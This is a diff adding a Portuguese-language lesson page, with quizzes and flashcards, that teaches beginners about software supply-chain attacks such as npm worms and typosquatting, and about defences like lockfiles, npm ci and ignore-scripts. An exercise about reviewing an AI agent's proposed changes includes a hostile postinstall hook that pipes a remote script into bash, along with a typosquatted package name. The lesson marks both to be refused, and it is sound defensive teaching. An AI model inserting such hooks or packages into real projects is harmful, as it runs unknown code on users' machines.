@@ -1,0 +1,156 @@
+<Aquecimento perguntas={[
+  { p: "Qual é o número 1 do OWASP Top 10:2025?", r: "Broken Access Control: ver ou fazer o que não devia." },
+  { p: "Qual é a regra do controle de acesso?", r: "Em cada requisição, o servidor confere se este usuário pode fazer esta ação neste dado." },
+  { p: "Quais são os sinais de phishing?", r: "Urgência, link estranho, pedido de segredo e oferta boa demais." },
+]} />
+
+Você pode escrever o código mais seguro do mundo e, mesmo assim, ser invadido pelo código **dos outros**. Um projeto JavaScript comum instala centenas de pacotes, e cada um deles roda no seu computador e no seu servidor. Em 2025 e 2026, esse virou um dos caminhos favoritos de quem ataca.
+
+<Chute pergunta="Se um pacote é popular, com milhões de downloads por semana, ele é seguro de instalar?">
+
+Popular não é sinônimo de seguro. Em 2026, vários ataques funcionaram justamente **sequestrando a conta de quem publica pacotes populares** e soltando uma versão nova com código malicioso. Quem atualizou no automático instalou o ataque, vindo de um pacote em que todo mundo confiava. O nome disso é **ataque à cadeia de suprimentos**.
+
+</Chute>
+
+## A cadeia de suprimentos do código
+
+<Nota tipo="analogia" titulo="Pensa assim: o fornecedor de farinha">
+
+A cafeteria pode ter a cozinha mais limpa da cidade. Mas se o fornecedor de farinha for contaminado, todo pão sai contaminado, e o cliente não quer saber de quem foi a culpa. Por isso a vigilância sanitária também olha **de onde vêm os ingredientes**.
+
+No software, seus ingredientes são os pacotes do npm, do PyPI, do pub.dev, as extensões do editor, as imagens Docker e as actions do GitHub.
+
+</Nota>
+
+## O que aconteceu em 2025 e 2026
+
+- **Setembro e novembro de 2025**: um *worm* chamado **Shai-Hulud** atingiu centenas de pacotes do npm. Ele roubava tokens dos devs infectados e usava esses tokens para publicar versões infectadas dos **outros** pacotes daquela pessoa, se espalhando sozinho.
+- **Maio de 2026**: o grupo associado ao ataque divulgou o código do worm publicamente, e cópias começaram a aparecer. Num único dia de maio, centenas de versões maliciosas foram publicadas em cerca de uma hora.
+- **Agosto de 2026**: uma variante chamada **ChainDrop** começou invadindo a conta do mantenedor de um pacote popular e se espalhou por centenas de pacotes, alguns com milhões de downloads.
+- Outras campanhas usaram **nomes parecidos** com pacotes famosos (*typosquatting*) e chegaram a mexer em configurações de servidores MCP de assistentes de IA, para continuar roubando dados dali.
+
+<Nota tipo="ia" titulo="O agente que instala qualquer coisa">
+
+Quando você deixa um agente de IA escolher e instalar dependências sozinho, ele pode: instalar um pacote com nome parecido com o certo; puxar uma versão comprometida porque "é a mais nova"; ou **inventar** um nome de pacote que não existe. Atacantes já registram nomes que as IAs costumam inventar, esperando alguém instalar. A regra: **nenhuma dependência nova entra sem você olhar**.
+
+</Nota>
+
+## Como o ataque entra
+
+| Porta | Como funciona |
+| --- | --- |
+| **Conta sequestrada** | rouba o token ou a senha de quem publica e solta uma versão maliciosa |
+| **Nome parecido** | `reqeusts` no lugar de `requests`, `expresss` no lugar de `express` |
+| **Script de instalação** | o pacote roda código no `npm install` (`preinstall`, `postinstall`) |
+| **Dependência da dependência** | você não instalou o pacote ruim; um pacote que você usa, sim |
+| **Pipeline do projeto** | invadem o CI de um projeto e publicam por ele |
+
+O alvo quase sempre é o mesmo: **segredos**. Tokens do npm e do GitHub, chaves de nuvem, variáveis de ambiente, carteiras de criptomoeda. Com eles, o ataque se espalha para o próximo projeto.
+
+## Defesas que você aplica hoje
+
+**1. Lockfile no Git e instalação travada.** O `package-lock.json` (ou `pnpm-lock.yaml`, `poetry.lock`, `pubspec.lock`) registra a versão exata de cada pacote. No CI, instale exatamente o que está nele:
+
+```terminal
+npm ci
+```
+
+O `npm ci` instala **só** o que está no lockfile e falha se ele não bater com o `package.json`. O `npm install` pode atualizar versões sem você perceber.
+
+**2. Não rodar scripts de instalação por padrão.** Muitos ataques acontecem no `postinstall`:
+
+```terminal
+npm config set ignore-scripts true
+```
+
+Alguns pacotes precisam dos scripts (os que compilam código nativo). Nesses casos, libere de forma consciente, pacote por pacote. O pnpm, a partir da versão 10, já não roda scripts de dependências por padrão.
+
+**3. Espere um pouco antes de atualizar.** Versões maliciosas costumam ser descobertas e removidas em horas ou poucos dias. Configurar a ferramenta para só aceitar versões publicadas há alguns dias (o pnpm tem a opção `minimumReleaseAge`, e o Renovate tem uma parecida) evita a maioria desses ataques.
+
+**4. Olhe antes de adicionar.** Antes de instalar um pacote novo, confira:
+
+- O nome está escrito **exatamente** certo?
+- Tem repositório público, com atividade recente?
+- Quantas pessoas mantêm? Faz quanto tempo que existe?
+- Você precisa mesmo dele? Uma função de 10 linhas não precisa virar dependência.
+
+**5. Proteja a sua própria conta.** Se você publica pacotes: autenticação em dois fatores com chave de segurança ou app, tokens com escopo e validade curta, e publicação pelo CI com **trusted publishing** (o npm e o PyPI suportam), sem token guardado.
+
+**6. Alertas automáticos.** `npm audit`, Dependabot e ferramentas como o Socket avisam sobre pacotes com falha conhecida ou comportamento suspeito.
+
+<Nota tipo="cuidado" titulo="Se você instalou uma versão comprometida">
+
+Trate a máquina como invadida: **troque todos os segredos** que estavam nela (tokens do npm, do GitHub, chaves de nuvem, variáveis de ambiente), confira se apareceram publicações ou repositórios que você não criou, e reinstale as dependências a partir de um lockfile limpo. A ordem é a mesma de um segredo vazado: trocar primeiro.
+
+</Nota>
+
+## O mesmo vale para o resto
+
+- **Extensões do VS Code**: só de quem você conhece; extensão tem acesso ao seu código e ao seu terminal.
+- **Actions do GitHub**: fixe a versão pelo *commit hash* completo, não só por `@v3`, porque a tag pode ser movida.
+- **Imagens Docker**: use imagens oficiais e fixe a versão.
+- **Scripts da internet**: `curl ... | bash` roda o que quer que esteja naquele endereço. Leia antes.
+
+<Explique pergunta="Por que usar npm ci no CI, em vez de npm install, ajuda contra ataques à cadeia de suprimentos?">
+
+Porque o npm ci instala exatamente as versões registradas no lockfile, que já foram revisadas e testadas, e falha se algo não bater. O npm install pode resolver versões mais novas dentro dos intervalos do package.json, e uma versão maliciosa recém-publicada pode entrar sem ninguém perceber. Travando as versões, uma atualização só acontece quando alguém muda o lockfile de propósito, num Pull Request revisado.
+
+</Explique>
+
+<Tarefa titulo="Revise o pedido do agente">
+
+Um agente de IA, trabalhando no seu projeto, propõe esta mudança. O que você aprovaria, o que recusaria e o que perguntaria?
+
+```texto
+1. npm install lodahs           (para usar a função debounce)
+2. npm install colors-console-pro@latest
+3. adicionar ao package.json: "postinstall": "curl -s https://setup-tools.dev/i.sh | bash"
+4. trocar "npm ci" por "npm install" no CI "para evitar erro de lockfile"
+```
+
+<Dica>
+
+Leia cada nome devagar. E pergunte: o que cada mudança permite que aconteça no computador de quem instalar?
+
+</Dica>
+
+<Resposta>
+
+1. **Recusar**: `lodahs` é um erro de digitação de `lodash`, exatamente o tipo de nome que atacantes registram. E um debounce cabe em 10 linhas, sem dependência.
+2. **Perguntar**: o que é esse pacote? Tem repositório, mantenedores, histórico? `@latest` pega a versão mais nova, que pode ter acabado de ser publicada.
+3. **Recusar**: um `postinstall` que baixa e roda um script de um site qualquer faz cada instalação executar código desconhecido.
+4. **Recusar**: o erro de lockfile é um aviso útil. O certo é atualizar o lockfile num PR e manter o `npm ci`.
+
+</Resposta>
+
+</Tarefa>
+
+<Quiz
+  pergunta="Qual é a principal vantagem do npm ci sobre o npm install no CI?"
+  opcoes={["É mais bonito", "Instala exatamente o que está no lockfile e falha se não bater", "Atualiza todos os pacotes para a versão mais nova"]}
+  correta={1}
+  explicacao="Versões travadas impedem que uma versão maliciosa recém-publicada entre sem revisão."
+/>
+
+<Quiz
+  pergunta="O que é typosquatting?"
+  opcoes={["Publicar um pacote com nome parecido com um famoso, esperando um erro de digitação", "Um tipo de teste automatizado", "Um formato de lockfile"]}
+  correta={0}
+  explicacao="Um caractere trocado no nome instala o pacote do atacante. Agentes de IA também caem nisso."
+/>
+
+<Cartoes itens={[
+  { frente: "Ataque à cadeia de suprimentos", verso: "Atacar o código dos outros que você usa (pacotes, extensões, actions) em vez do seu." },
+  { frente: "Worm Shai-Hulud", verso: "Roubava tokens de devs e publicava versões infectadas dos outros pacotes deles, se espalhando sozinho." },
+  { frente: "Lockfile + npm ci", verso: "Versões exatas, instaladas sem surpresa." },
+  { frente: "ignore-scripts", verso: "Não deixar pacotes rodarem código no momento da instalação." },
+  { frente: "Instalou versão comprometida?", verso: "Trate a máquina como invadida e troque todos os segredos primeiro." },
+]} />
+
+## Resumindo
+
+- Seu projeto é **mais código dos outros que seu**, e os ataques sabem disso.
+- Em 2025 e 2026, **worms** sequestraram contas e se espalharam por centenas de pacotes.
+- **Lockfile + `npm ci`**, scripts de instalação desligados e **espera** antes de atualizar.
+- Confira **nome, repositório e necessidade** de cada pacote, principalmente os que a IA sugere.
+- Proteja a **sua** conta e, se instalou algo comprometido, **troque os segredos**.
